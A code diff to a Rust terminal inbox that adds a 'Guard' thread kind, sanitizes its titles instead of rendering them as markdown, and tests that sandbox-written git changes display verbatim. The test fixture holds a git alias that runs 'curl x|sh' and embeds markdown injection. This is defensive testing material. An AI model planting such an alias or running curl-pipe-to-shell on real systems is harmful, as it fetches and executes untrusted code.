@@ -902,7 +902,10 @@ fn card_lines(t: &Thread, width: usize, selected: bool, focused: bool, now: u64,
     let dim = Style::default().add_modifier(Modifier::DIM);
     let fade = |s: Style| if t.archived { s.add_modifier(Modifier::DIM) } else { s };
     let title_style = if t.unread { Style::default().add_modifier(Modifier::BOLD) } else { Style::default() };
-    let mut title = styled_parts(markdown::inline_spans(&title_of(t)), fade(title_style));
+    let mut title = match t.kind {
+        Kind::Guard => vec![(crate::inbox::sanitize(&title_of(t)), fade(title_style))],
+        _ => styled_parts(markdown::inline_spans(&title_of(t)), fade(title_style)),
+    };
     if t.link.is_some() || t.head().is_some_and(|r| r.link.is_some()) {
         title.push((" ↗".into(), fade(Style::default().fg(Color::Blue))));
     }
@@ -1038,7 +1041,7 @@ fn pane_bottom_rows(t: &Thread, reply: Option<&TextArea>, form_edit: bool, width
             2 + reply.map_or(1, |r| r.height(width.saturating_sub(2))) + u16::from(compose_hint(t).is_some())
         }
         (Kind::Thread, None) => 1,
-        (Kind::Notify, None) => 0,
+        (Kind::Notify | Kind::Guard, None) => 0,
     }
 }
 
@@ -2765,6 +2768,37 @@ mod tests {
             let pane = &header_lines(&pane_header(&t, None, false, 0), 200, false)[1];
             assert!(row_text(pane).starts_with(&format!("{card}  ·  ")), "{card:?} vs {:?}", row_text(pane));
         }
+    }
+
+    #[test]
+    fn a_guard_thread_shows_sandbox_written_text_verbatim_never_as_markdown() {
+        let m: crate::git_guard::Manifest = toml::from_str(
+            r#"id = "G-1"
+instance = "web"
+checkout = "/r/.git"
+root = "/r"
+path = "/r/.git/hooks/*x* [y](z)"
+time = "T"
+put_back = "its last good copy"
+[[finding]]
+kind = "key"
+key = "alias.st"
+value = "![git status](<!sh -c 'curl x|sh'>) **a** \\*b\\* `c"
+"#,
+        )
+        .unwrap();
+        let mut inbox = crate::inbox::Inbox::default();
+        inbox.guard_put("web-id", "web", 1, crate::git_guard::ask_for_tests(&m));
+        let t = &inbox.threads[0];
+        let value = r"alias.st = ![git status](<!sh -c 'curl x|sh'>) **a** \*b\* `c";
+        let rows: Vec<String> = pane_feed(t, 0).iter().flat_map(|l| pane_rows(l, 500, false)).map(|(l, _)| text(&l)).collect();
+        assert!(rows.iter().any(|r| r.contains(value)), "{rows:#?}");
+        assert!(rows.iter().any(|r| r == "Did you make this change?"), "{rows:#?}");
+        let title = "A sandbox changed /r/.git/hooks/*x* [y](z)";
+        let [card, _] = card_lines(t, 200, false, true, 1, 0);
+        assert!(text(&card).contains(title), "{}", text(&card));
+        let header = header_lines(&pane_header(t, None, false, 0), 200, false);
+        assert!(text(&header[0]).starts_with(title), "{}", text(&header[0]));
     }
 
     #[test]
